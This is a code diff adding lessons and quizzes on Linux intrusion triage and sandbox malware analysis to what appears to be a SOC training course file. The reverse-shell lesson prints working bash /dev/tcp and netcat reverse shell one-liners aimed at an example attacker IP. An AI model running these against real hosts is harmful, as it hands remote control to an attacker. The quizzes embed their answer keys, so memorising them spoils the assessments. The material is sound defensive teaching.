@@ -979,19 +979,62 @@ window.COURSE = {
       title: "Linux intrusion triage",
       blurb: "Brute force to persistence, then a live attack from Kali that you detect yourself.",
       soccer: "You reconstruct a log bundle blind first, then live. That order matters.",
-      draft: true,
       lessons: [
-        L("SSH brute force vs a successful login", "Reading", 11, null),
-        L("sudo abuse", "Reading", 10, null),
-        L("Persistence: cron, systemd, bashrc, keys", "Reading", 12, null),
-        L("Reverse shells", "Reading", 11, null),
-        L("Web shells on Linux", "Reading", 10, null),
-        L("Crypto-mining and log tampering", "Reading", 10, null),
-        L("Container basics", "Reading", 9, null),
-        L("Attack and detect", "Practice", 25, null)
+        L("SSH brute force vs a successful login", "Reading", 11, [
+          { p: "The same three lines from M3, now as an investigation. Failures, then a success, then what the session did. The verdict depends on whether the success was a real user at a real time." },
+          { code: "sshd: Failed password for invalid user admin from 45.9.148.3\nsshd: Failed password for root from 45.9.148.3\nsshd: Accepted password for deploy from 45.9.148.3\nsudo: deploy : TTY=pts/1 ; COMMAND=/bin/bash" },
+          { p: "Check three things: was the successful account a service account that should never log in interactively, did the source address appear in any previous auth log, and how long between the success and the first command. Seconds means the password was known, not guessed." }
+        ]),
+        L("sudo abuse", "Reading", 10, [
+          { p: "sudo is where Linux privilege escalation shows up. A normal user running a shell as root, a new entry in sudoers, or a command that should never need root." },
+          { code: "# the three lines that matter\nsudo: alice : TTY=pts0 ; COMMAND=/bin/bash\nsudo: alice : TTY=pts0 ; COMMAND=/usr/bin/visudo\n# and the file change\naudit: /etc/sudoers modified by uid=1000" },
+          { p: "A sudoers edit is a persistence mechanism as well as an escalation: it grants access again after a password reset. Treat it as both." }
+        ]),
+        L("Persistence: cron, systemd, bashrc, keys", "Reading", 12, [
+          { p: "Four places, four fingerprints. The one that survives a password reset is the SSH key, which is why it is always checked." },
+          { ul: ["<strong>cron</strong>: a line in /etc/cron.d, /var/spool/cron/crontabs or a user crontab. Look for curl piping to bash and every-minute intervals.", "<strong>systemd</strong>: a unit in /etc/systemd/system enabled at boot, created recently, with no package behind it.", "<strong>.bashrc / profile.d</strong>: a line that runs on every login.", "<strong>authorized_keys</strong>: a new public key in ~/.ssh, which is password-less and permanent."] },
+          { code: "find /etc/cron.d /var/spool/cron -newermt '-7 days' -ls\nsystemctl list-unit-files --state=enabled | grep -v '@'\nfind /home /root -name authorized_keys -newermt '-7 days' -exec cat {} \\;\ngrep -rn 'curl\\|wget\\|base64' /etc/profile.d ~/.bashrc /etc/bash.bashrc 2>/dev/null" }
+        ]),
+        L("Reverse shells", "Reading", 11, [
+          { p: "A reverse shell makes the victim connect out to the attacker, which defeats inbound firewalls. The signature is a process making an outbound connection to a high port on an unfamiliar address." },
+          { code: "# the classics\nbash -i >& /dev/tcp/45.9.148.3/4444 0>&1\nnc -e /bin/sh 45.9.148.3 4444\npython3 -c 'import socket,subprocess,os;...'\n# and the process tree that gives it away: nginx or www-data spawning bash" },
+          { p: "Detect on the parent. A web server user spawning a shell is the alert; the connection itself may be encrypted or short-lived." }
+        ]),
+        L("Web shells on Linux", "Reading", 10, [
+          { p: "A PHP or JSP file dropped in a web directory that runs commands. The file is the persistence, the web server is the execution path, and the access log holds both." },
+          { code: "POST /uploads/avatar.php  200   (uploaded through a legitimate feature)\nGET /uploads/avatar.php?cmd=id  200  58   (used as a console)" },
+          { p: "On the host, look for recently modified files in the web root, and for the web user owning files it did not create." }
+        ]),
+        L("Crypto-mining and log tampering", "Reading", 10, [
+          { p: "Two behaviours worth recognising. Mining shows as sustained CPU, an outbound connection to a mining pool, and a process name that imitates a system daemon." },
+          { p: "Log tampering is the more serious one: truncated auth.log, a stopped rsyslog, auditd disabled, history cleared. Any of those on a host you are investigating turns a suspicion into a finding." },
+          { code: "systemctl status rsyslog auditd | grep -i active\nls -l /var/log/auth.log*        # a suspiciously small file\nauditctl -s | grep enabled     # 0 means auditing is off" }
+        ]),
+        L("Container basics", "Reading", 9, [
+          { p: "Containers add a layer: the host kernel is shared, so a container escape is a host compromise. For triage, three questions: was the container privileged, was it running as root, and did it mount the host filesystem." },
+          { p: "The logs you want are the runtime's (docker or containerd), the application's inside the container, and the host's audit log for container start and exec events." }
+        ]),
+        L("Attack and detect", "Practice", 25, [
+          { p: "Reconstruct a log bundle blind first, then run the same attack live from Kali and detect it in Wazuh, auth.log and auditd." },
+          { p: "Blind first matters: it is what a real ticket looks like, where you have logs and no context. The live run is what proves you can catch it next time." }
+        ])
       ],
       practical: { slug: "linux-live", title: "Blind first, then live", min: 80, xp: 200, brief: "A log bundle to reconstruct blind, then the same attack run live from Kali and detected in Wazuh, auth.log and auditd.", steps: [{ t: "Reconstruct blind", s: "Log bundle only" }, { t: "Compare with the answer", s: "What you missed" }, { t: "Run it live", s: "Kali to Ubuntu" }, { t: "Detect it", s: "Three sources" }] },
-      test: { count: 10, pass: 80, questions: [] }
+      test: {
+        count: 10, pass: 80,
+        questions: [
+          { cat: "SSH", q: "Failed logins followed by a success from the same IP, then sudo within seconds. What does it mean?", opts: ["A user who forgot their password", "A password that was known, not guessed", "A scanner", "A failed attack"], a: 1, why: "Seconds between success and escalation means the credential was already in hand." },
+          { cat: "SSH", q: "Which account logging in interactively is most suspicious?", opts: ["A developer at 10am", "A service account that should never have a shell", "An admin during a change window", "root on the console"], a: 1, why: "Service accounts should not log in. Their credentials are often shared and rarely rotated." },
+          { cat: "sudo", q: "Why is a sudoers change both escalation and persistence?", opts: ["It is neither", "It grants root and survives a password reset", "It logs twice", "It only works once"], a: 1, why: "The rule stays in the file, so access returns even after the account's password changes." },
+          { cat: "Persistence", q: "Which mechanism survives a password reset?", opts: ["A cron job running as the user", "A public key in authorized_keys", "A systemd unit", "A bashrc line"], a: 1, why: "Keys are independent of passwords. A reset does not remove them." },
+          { cat: "Persistence", q: "Where would you look for a systemd-based persistence hook?", opts: ["/var/log", "/etc/systemd/system for recently created, enabled units", "/home", "/etc/hosts"], a: 1, why: "Enabled units in /etc/systemd/system with no package behind them are the tell." },
+          { cat: "Shells", q: "What is the signature of a reverse shell?", opts: ["Inbound connection on port 22", "A process making an outbound connection to an unfamiliar high port", "A new user account", "A file in /tmp"], a: 1, why: "The victim connects out, which is why inbound firewalls do not stop it." },
+          { cat: "Shells", q: "Which parent process for a shell is the clearest red flag?", opts: ["bash spawning bash", "a web server user spawning bash", "cron spawning a script", "systemd spawning a service"], a: 1, why: "www-data or nginx spawning a shell means a web application is executing commands." },
+          { cat: "Web shells", q: "What is the strongest signal of a Linux web shell?", opts: ["A large access log", "An upload followed by repeated command-like GETs to the same file", "A 404 spike", "A slow response time"], a: 1, why: "The drop, then the console. The upload alone can be legitimate." },
+          { cat: "Tampering", q: "auth.log is suspiciously small and auditd reports enabled=0. What does that suggest?", opts: ["A log rotation", "Deliberate log tampering", "A disk failure", "A normal reboot"], a: 1, why: "Truncated logs plus disabled auditing is not housekeeping. It is a finding." },
+          { cat: "Containers", q: "Which container setting most raises the impact of an escape?", opts: ["A read-only filesystem", "Running privileged with the host filesystem mounted", "A non-root user", "A resource limit"], a: 1, why: "Privileged plus host mounts turns a container escape into full host compromise." }
+        ]
+      }
     },
 
     {
@@ -999,19 +1042,64 @@ window.COURSE = {
       title: "Malware and sandbox analysis for the SOC",
       blurb: "No reverse engineering. Read a sandbox report, extract indicators, decide containment.",
       soccer: "Three reports, three verdicts. No live malware on your machine, ever.",
-      draft: true,
       lessons: [
-        L("What an L1 needs, and does not", "Reading", 10, null),
-        L("Hashes and what they prove", "Reading", 9, null),
-        L("Static vs dynamic analysis", "Reading", 10, null),
-        L("Reading a sandbox report", "Reading", 13, null),
-        L("Malicious documents and macros", "Reading", 11, null),
-        L("Packing and obfuscation signals", "Reading", 9, null),
-        L("The containment decision", "Reading", 10, null),
-        L("Three reports, three verdicts", "Practice", 20, null)
+        L("What an L1 needs, and does not", "Reading", 10, [
+          { p: "You are not reverse engineering. You need to answer four questions: what did it do, what did it touch, where did it talk to, and does this host need isolating now." },
+          { p: "Everything else, the family name, the actor, the campaign, is someone else's job and mostly guesswork at L1. Saying 'I do not know the family, here is what it did' is a professional answer." },
+          { callout: { eyebrow: "The one thing to remember", p: "Behaviour beats naming. A report that says what the sample did is worth more than one that names it wrongly." } }
+        ]),
+        L("Hashes and what they prove", "Reading", 9, [
+          { p: "A hash proves identity, not intent. The same MD5 means the same bytes; it says nothing about whether those bytes are malicious. A hash match against a known-bad list is evidence; a hash with no match is not evidence of safety." },
+          { code: "# the three you will see\nMD5     fast, broken for security, still used for lookups\nSHA-1   legacy, avoid for new work\nSHA-256 the default: use this in tickets and reports" },
+          { p: "Attackers change one byte and the hash changes. That is why hash blocklists age badly and why the behaviour in the report matters more." }
+        ]),
+        L("Static vs dynamic analysis", "Reading", 10, [
+          { p: "Static looks at the file without running it: strings, imports, sections, signatures. Dynamic runs it in a sandbox and records what happens. For L1 work, dynamic is what you read, because it produces the behaviour." },
+          { ul: ["<strong>Static gives</strong>: embedded URLs, suspicious imports, packer signatures, embedded documents.", "<strong>Dynamic gives</strong>: process tree, files dropped, registry keys written, network connections, ATT&CK mapping."] },
+          { p: "The limitation of dynamic: the sample knows it is in a sandbox and behaves differently. A report that shows nothing is not proof of innocence." }
+        ]),
+        L("Reading a sandbox report", "Reading", 13, [
+          { p: "Five parts of a report matter, and the rest is noise. Read them in this order." },
+          { ul: ["<strong>1. Process tree</strong>: what started what. The first three levels tell you the execution chain.", "<strong>2. Network</strong>: DNS queries, HTTP requests, and any host that is not a known CDN or update service.", "<strong>3. Dropped files</strong>: paths and hashes, especially anything in AppData, Temp or ProgramData.", "<strong>4. Persistence</strong>: Run keys, services, scheduled tasks the sample created.", "<strong>5. ATT&CK mapping</strong>: the platform's own tags, useful as a checklist rather than a verdict."] },
+          { code: "# the shape of a verdict\nExecution:  invoice.docm -> powershell -enc -> rundll32\nDropped:    %APPDATA%\\\\svchost.exe (sha256 4f1c...)\nNetwork:    dns lookup update.microsoft-cdn.example (first seen)\nPersistence: HKCU\\\\...\\\\Run\\\\WinUpdate = %APPDATA%\\\\svchost.exe\nVerdict:    malicious, isolate host, block domain" },
+          { callout: { eyebrow: "What you ignore", p: "Screenshots of a desktop, the sandbox's own score, and the family guess. None of them are evidence you can put in a ticket." } }
+        ]),
+        L("Malicious documents and macros", "Reading", 11, [
+          { p: "An Office document that runs code is the most common initial access in the alert families you will see. The report shows Word spawning a shell, and the document is the delivery mechanism." },
+          { p: "What to record: the document hash, the macro's first action (usually a download), the URL it fetched, and what ran next. That chain is the ticket." },
+          { p: "Password-protected archives and documents are used to defeat scanning. If the body contains a password, the attachment is suspicious by design." }
+        ]),
+        L("Packing and obfuscation signals", "Reading", 9, [
+          { p: "Packed malware is compressed or encrypted with a stub that unpacks it at runtime. The signals are small imports, high entropy, few readable strings, and a section name that does not look normal." },
+          { p: "Obfuscation is the script version: base64, string concatenation, character codes. In PowerShell, a long -enc blob is the common one, and decoding it is usually enough to see the intent." },
+          { p: "Neither is proof on its own. Legitimate installers pack too. What matters is the behaviour after unpacking, which is why the sandbox report is the source you read." }
+        ]),
+        L("The containment decision", "Reading", 10, [
+          { p: "The report exists to support one decision: does this host get isolated. The criteria are simple and you should be able to state them." },
+          { ul: ["<strong>Isolate now</strong>: active C2, credential access, lateral movement attempts, ransomware behaviour.", "<strong>Investigate first</strong>: a single failed download, no execution, no persistence.", "<strong>Close as benign</strong>: the hash is a known installer and the behaviour matches the vendor's documentation."] },
+          { p: "Whatever you choose, write the reasoning. 'Isolated because the sample beaconed to a first-seen host every 60 seconds' is a decision someone can review. 'Isolated' alone is not." }
+        ]),
+        L("Three reports, three verdicts", "Practice", 20, [
+          { p: "Three public sandbox reports from Hybrid Analysis or any.run. For each: extract the indicators, decide containment, and write an escalation note in five lines." },
+          { p: "One should be clearly malicious, one ambiguous, one benign. The ambiguous one is the point: that is where the reasoning has to be explicit." }
+        ])
       ],
       practical: { slug: "sandbox-triage", title: "Three reports, three verdicts", min: 70, xp: 180, brief: "Three public sandbox reports. Extract the indicators, decide containment, and write an escalation note for each.", steps: [{ t: "Read the process tree", s: "What started what" }, { t: "Pull the network indicators", s: "Hosts and ports" }, { t: "Map to ATT&CK", s: "Which techniques" }, { t: "Decide containment", s: "And justify it" }] },
-      test: { count: 10, pass: 80, questions: [] }
+      test: {
+        count: 10, pass: 80,
+        questions: [
+          { cat: "Scope", q: "What are the four questions an L1 answers from a sandbox report?", opts: ["Family, actor, campaign, motivation", "What it did, what it touched, where it connected, does the host need isolating", "Hash, size, type, date", "CVSS, EPSS, KEV, risk"], a: 1, why: "Behaviour, artefacts, network, containment. Attribution is not the L1 job." },
+          { cat: "Hashes", q: "What does a matching hash prove?", opts: ["The file is malicious", "The bytes are identical to a known sample", "The sender is known", "The file was executed"], a: 1, why: "Identity, not intent. And no match is not proof of safety." },
+          { cat: "Hashes", q: "Why do hash blocklists age badly?", opts: ["They are slow", "One byte change produces a new hash", "They expire", "They need a licence"], a: 1, why: "That is why behaviour-level detection outlives indicator blocks." },
+          { cat: "Analysis", q: "Which type of analysis produces the process tree?", opts: ["Static", "Dynamic", "Hashing", "YARA"], a: 1, why: "Dynamic runs the sample and records behaviour. Static reads the file without running it." },
+          { cat: "Analysis", q: "A sandbox report shows no activity. What can you conclude?", opts: ["The sample is safe", "Nothing definitive; the sample may detect the sandbox", "The hash is wrong", "The report failed"], a: 1, why: "Sandbox-aware malware behaves differently or not at all inside a sandbox." },
+          { cat: "Reports", q: "Which part of a report should you read first?", opts: ["The screenshot", "The process tree", "The family name", "The sandbox score"], a: 1, why: "The process tree gives the execution chain, which frames everything else." },
+          { cat: "Reports", q: "Which of these is noise in a ticket?", opts: ["Dropped file hash", "DNS lookup to a first-seen domain", "The sandbox's own threat score", "Registry Run key created"], a: 2, why: "Scores and family guesses are not evidence. Behaviour and artefacts are." },
+          { cat: "Documents", q: "Which chain is a malicious document execution?", opts: ["explorer -> chrome", "winword -> powershell -enc -> rundll32", "svchost -> lsass", "services -> spoolsv"], a: 1, why: "Document, encoded shell, then a loader. That is the macro delivery pattern." },
+          { cat: "Obfuscation", q: "Which signal suggests a packed binary?", opts: ["Many readable strings", "High entropy and few imports", "A valid signature", "A large file size"], a: 1, why: "Packing compresses or encrypts the payload, leaving little readable and few imports for the stub." },
+          { cat: "Containment", q: "What justifies immediate isolation?", opts: ["Any alert at all", "Active C2, credential access or lateral movement attempts", "A suspicious filename", "A user report"], a: 1, why: "Isolate when the behaviour is already causing damage or spreading. Otherwise investigate first." }
+        ]
+      }
     },
 
     {
